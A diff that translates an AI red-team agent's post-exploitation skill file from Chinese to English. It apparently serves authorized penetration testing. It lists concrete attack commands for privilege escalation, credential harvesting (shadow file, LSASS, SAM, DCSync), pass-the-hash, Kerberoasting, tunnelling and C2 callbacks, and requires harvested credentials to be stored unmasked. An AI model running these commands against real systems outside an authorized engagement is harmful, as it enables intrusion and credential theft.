@@ -1,91 +1,91 @@
 ---
 name: redteam-ops
-description: 拿到初始访问或一个可用凭据后做后渗透时调用——提权、凭据收集、横向移动、域内专项、隧道与数据获取，以及每一步的证据与边界纪律。当 worker 意图涉及「后渗透/提权/横移/域/内网」时使用。
+description: Call this skill when doing post-exploitation after obtaining initial access or a usable credential — privilege escalation, credential collection, lateral movement, domain-specific operations, tunnels and data acquisition, plus the evidence and boundary discipline for every step. Use when the worker intent involves post-exploitation / privilege escalation / lateral movement / domain / internal network.
 tags:
   cwe: [CWE-269, CWE-522, CWE-250, CWE-732]
   attack: [TA0004, TA0008, TA0006, TA0005, TA0010]
   class: [post-exploitation, privilege-escalation, lateral-movement, credential-access]
 ---
 
-# 红队后渗透方法论
+# Red Team Post-Exploitation Methodology
 
-## 边界与禁止
+## Boundaries and prohibitions
 
-- 仅在授权范围内操作，遵守【操作约束】；单步最小验证，不批量、不破坏。
-- 不删除/篡改业务数据；敏感数据点到为止（证明可访问即可），不批量导出、不留存、不外传。
-- 权限维持只做「演示可行」（落一条 fact 说明手法与条件），**不实际部署**长期后门。
-- 所有操作必须留证（截图/命令输出/流量 ID），凭据与令牌**全文**写入 fact（不缩写、不掩码——这是后续横向的弹药）。
+- Operate only within the authorized scope and follow the 【operation constraints】; verify with the minimum single step, no bulk operations, no destruction.
+- Do not delete/tamper with business data; for sensitive data stop at the point (proving that it is accessible is enough), do not export it in bulk, do not keep it, do not pass it on.
+- Persistence is only demonstrated as feasible (write a fact describing the technique and the conditions), and **do not actually deploy** a long-term backdoor.
+- Every operation must leave evidence (screenshot/command output/traffic ID), and credentials and tokens must be written into the fact **in full** (no abbreviation, no masking — this is the ammunition for the subsequent lateral movement).
 
-## 阶段 0：落地稳定化
+## Stage 0: Stabilize the foothold
 
-1. 确认身份与权限：`whoami / id`、`whoami /priv`（Windows）、`hostname`。
-2. 确认网络位置：`ip addr` / `ifconfig` / `route print`，标注可达内网段（哪些网段值得横向）。
-3. 摸清防御面：是否有 EDR/杀软（`ps aux | grep -i defend`、Windows Defender 事件）、出口是否受限。
-4. **先落一条 fact** 记录「初始访问点 + 身份 + 可达网段」——后续意图靠它接续。
+1. Confirm the identity and the privileges: `whoami / id`, `whoami /priv` (Windows), `hostname`.
+2. Confirm the network position: `ip addr` / `ifconfig` / `route print`, and mark the reachable internal ranges (which ranges are worth moving laterally into).
+3. Map the defense surface: whether there is an EDR/AV (`ps aux | grep -i defend`, Windows Defender events), and whether egress is restricted.
+4. **First write a fact** recording the "initial access point + identity + reachable ranges" — the later intents continue from it.
 
-## 阶段 1：提权
+## Stage 1: Privilege escalation
 
-### Linux 速查
-- `sudo -l`（GTFOBins 对照）；`id` 是否在 docker/lxd/disk 组；
-- SUID：`find / -perm -4000 -type f 2>/dev/null`（对照 GTFOBins）；
-- 定时任务：`cat /etc/crontab`、`ls -la /etc/cron.d/`、`crontab -l`（可写脚本 = 提权）；
-- 可写服务配置：`systemctl list-units --type=service` + `ls -la /etc/systemd/system/`；
-- 内核/发行版版本 → `search_vulns` 查本地提权 CVE（先 `uname -a`、`cat /etc/os-release`）；
-- 环境与历史：`env`、`~/.bash_history`、`~/.ssh/`、`/etc/passwd` 可写性；
-- 计划用 linpeas/pspy（宿主工具已装）：`linpeas.sh` 输出保存为证据文件。
+### Linux quick reference
+- `sudo -l` (check against GTFOBins); whether `id` is in the docker/lxd/disk group;
+- SUID: `find / -perm -4000 -type f 2>/dev/null` (check against GTFOBins);
+- Scheduled tasks: `cat /etc/crontab`, `ls -la /etc/cron.d/`, `crontab -l` (a writable script = privilege escalation);
+- Writable service configuration: `systemctl list-units --type=service` + `ls -la /etc/systemd/system/`;
+- Kernel/distribution version → `search_vulns` for local privilege escalation CVEs (run `uname -a`, `cat /etc/os-release` first);
+- Environment and history: `env`, `~/.bash_history`, `~/.ssh/`, the writability of `/etc/passwd`;
+- Plan to use linpeas/pspy (the host tools are already installed): save the `linpeas.sh` output as an evidence file.
 
-### Windows 速查
-- `whoami /priv`：SeImpersonate/SeAssignPrimaryToken → Potato 系；SeDebug → 注入 LSASS；
-- `whoami /groups`：是否本地管理员/域组；
-- 未加引号服务路径：`wmic service get name,pathname,startmode | findstr /i "auto"`；
-- 计划任务与服务权限：`schtasks /query /fo LIST /v`、`accesschk.exe`；
-- 存储凭据：`cmdkey /list`、浏览器配置、`Get-ChildItem -Recurse -Force $env:APPDATA`；
-- 全面体检用 winPEAS（宿主工具）。
+### Windows quick reference
+- `whoami /priv`: SeImpersonate/SeAssignPrimaryToken → the Potato family; SeDebug → inject into LSASS;
+- `whoami /groups`: whether it is a local administrator / a domain group;
+- Unquoted service paths: `wmic service get name,pathname,startmode | findstr /i "auto"`;
+- Scheduled task and service permissions: `schtasks /query /fo LIST /v`, `accesschk.exe`;
+- Stored credentials: `cmdkey /list`, browser profiles, `Get-ChildItem -Recurse -Force $env:APPDATA`;
+- Use winPEAS for a full checkup (host tool).
 
-## 阶段 2：凭据收集
+## Stage 2: Credential collection
 
-- Linux：`/etc/shadow`（可读时）、应用配置（.env / config.php / application.yml / settings.py）、
-  SSH 私钥、数据库连接串、云元数据（见 cloud 技能）、CI/CD token；
-- Windows：LSASS dump（需权限）、SAM/SYSTEM、DPAPI、组策略首选项 GPP；
-- 每得到一组凭据：**立即 fact 落库**（用户名/口令或 hash/来源主机/适用服务），并 `auth_request`
-  组装验证请求（HTTP 侧）或 `netexec`/`smbclient` 验证（SMB 侧）；
-- **不要凭号**：判断锁定策略前最多 2-3 次尝试；域账号喷之前先查 `net accounts`。
+- Linux: `/etc/shadow` (when readable), application configuration (.env / config.php / application.yml / settings.py),
+  SSH private keys, database connection strings, cloud metadata (see the cloud skills), CI/CD tokens;
+- Windows: LSASS dump (requires privileges), SAM/SYSTEM, DPAPI, group policy preferences GPP;
+- Every time you obtain a set of credentials: **immediately record it in a fact** (username/password or hash/source host/applicable service), and use `auth_request`
+  to assemble the verification request (HTTP side) or `netexec`/`smbclient` to verify (SMB side);
+- **Do not brute force accounts**: at most 2-3 attempts before determining the lockout policy; check `net accounts` before spraying domain accounts.
 
-## 阶段 3：横向移动
+## Stage 3: Lateral movement
 
-1. 用已有凭据直连：SSH/RDP/SMB/WinRM/数据库（先 `nmap -sV -p 22,445,3389,5985,1433` 确认开放面）；
-2. impacket：`psexec.py` / `wmiexec.py` / `smbexec.py` / `secretsdump.py`（已含命令包装器）；
-3. Pass-the-hash / Pass-the-ticket：`impacket-wmiexec -hashes :<NTLM> user@host`；
-4. 隧道：`chisel`（HTTP 隧道）、`ligolo-ng`（TUN）、`ssh -D`（socks5）；优先选择目标出网允许的形态；
-5. 横向扫描收敛：只打已证明归属的网段，`nmap -sT --top-ports 100 -iL ips.txt`；
-6. 每跳记录 provenance：从哪台、用什么凭据、到哪台——事实链缺一环，报告就不可信。
+1. Connect directly with the existing credentials: SSH/RDP/SMB/WinRM/database (first run `nmap -sV -p 22,445,3389,5985,1433` to confirm the open surface);
+2. impacket: `psexec.py` / `wmiexec.py` / `smbexec.py` / `secretsdump.py` (the command wrappers are already included);
+3. Pass-the-hash / Pass-the-ticket: `impacket-wmiexec -hashes :<NTLM> user@host`;
+4. Tunnels: `chisel` (HTTP tunnel), `ligolo-ng` (TUN), `ssh -D` (socks5); prefer the form the target's egress allows;
+5. Converge the lateral scan: only hit the ranges whose ownership is already proven, `nmap -sT --top-ports 100 -iL ips.txt`;
+6. Record the provenance of every hop: from which host, with which credentials, to which host — if one link of the fact chain is missing, the report is not credible.
 
-## 阶段 4：Windows 域环境专项
+## Stage 4: Windows domain environment operations
 
-- 枚举：`net user /domain`、`net group "Domain Admins" /domain`、`Get-ADUser -Filter *`；
-- Kerberoasting：`impacket-GetUserSPNs domain/user:pass -dc-ip <DC> -request` → hashcat -m 13100；
-- AS-REP：`impacket-GetNPUsers domain/ -usersfile users.txt -no-pass -format hashcat`；
-- DCSync：`impacket-secretsdump domain/admin:pass@dc`（需 Replicating Directory Changes 权限）；
-- ADCS：`certipy find -u user@domain -p pass -dc-ip dc`（ESC1-ESC8 模板误配）；
-- 委派：`impacket-findDelegation`；
-- 攻击路径可视化可选 BloodHound（SharpHound 采集 → 分析），把关键路径写进 fact。
+- Enumeration: `net user /domain`, `net group "Domain Admins" /domain`, `Get-ADUser -Filter *`;
+- Kerberoasting: `impacket-GetUserSPNs domain/user:pass -dc-ip <DC> -request` → hashcat -m 13100;
+- AS-REP: `impacket-GetNPUsers domain/ -usersfile users.txt -no-pass -format hashcat`;
+- DCSync: `impacket-secretsdump domain/admin:pass@dc` (requires the Replicating Directory Changes privilege);
+- ADCS: `certipy find -u user@domain -p pass -dc-ip dc` (ESC1-ESC8 template misconfiguration);
+- Delegation: `impacket-findDelegation`;
+- BloodHound is optional for visualizing the attack path (SharpHound collection → analysis); write the key paths into a fact.
 
-## 阶段 5：数据获取与目标达成
+## Stage 5: Data acquisition and goal achievement
 
-- 先明确「证明什么」：后台权限/某类数据可读/某接口可控——用最小读取证明，不拖库；
-- 数据库只读证明：`SELECT ... LIMIT 1`；文件只取一条样本；
-- 每次数据读取都要 `save_evidence` 并对 source_url/文件名负责；
-- 内网横向拿到的**新服务/新资产登记进资产库**（`insert_assets` / `add_task_scope`），
-  未测资产用 `list_untested_assets` 规划下一步。
+- First clarify "what to prove": backend privilege / readability of a certain class of data / controllability of a certain interface — prove it with the minimum read, do not dump the database;
+- Read-only database proof: `SELECT ... LIMIT 1`; take only one sample of a file;
+- Every data read requires `save_evidence` and you are accountable for the source_url/file name;
+- **Register the new services / new assets obtained by lateral movement into the asset inventory** (`insert_assets` / `add_task_scope`),
+  and plan the next step for the untested assets with `list_untested_assets`.
 
-## 回连与 C2（平台内建，别手搭）
+## Callback and C2 (built into the platform, do not build your own)
 
-- `listener_start` 起监听，返回解析后的回连地址；payload 直接用返回地址生成；
-- 回连落在 `listener_sessions`，逐会话留证；**不要**自建公网 C2；
-- 出口形态按平台 C2 配置（direct / SSH 中继 / manual），不自作主张开公网端口。
+- `listener_start` starts the listener and returns the resolved callback address; generate the payload directly with the returned address;
+- The callbacks land in `listener_sessions`, keep the evidence per session; **do not** build your own public C2;
+- The egress form follows the platform C2 configuration (direct / SSH relay / manual), do not open public ports on your own initiative.
 
-## 证据与失败处理
+## Evidence and failure handling
 
-- 失败也要落 fact（「测了 X，无 Y」），避免重复尝试与报告里重复叙述；
-- 提权/横移尝试被拦（EDR/WAF/策略）→ 记录拦截形态与前置条件，不要反复硬打；
-- confidence：直接看到=observed，推断=inferred；推断不能升格为 finding 证据。
+- Failures must also be recorded in a fact ("tested X, no Y"), to avoid repeated attempts and repeated narration in the report;
+- When a privilege escalation / lateral movement attempt is blocked (EDR/WAF/policy) → record the blocking form and the preconditions, do not keep hammering;
+- confidence: directly seen = observed, inferred = inferred; an inference cannot be promoted to finding evidence.
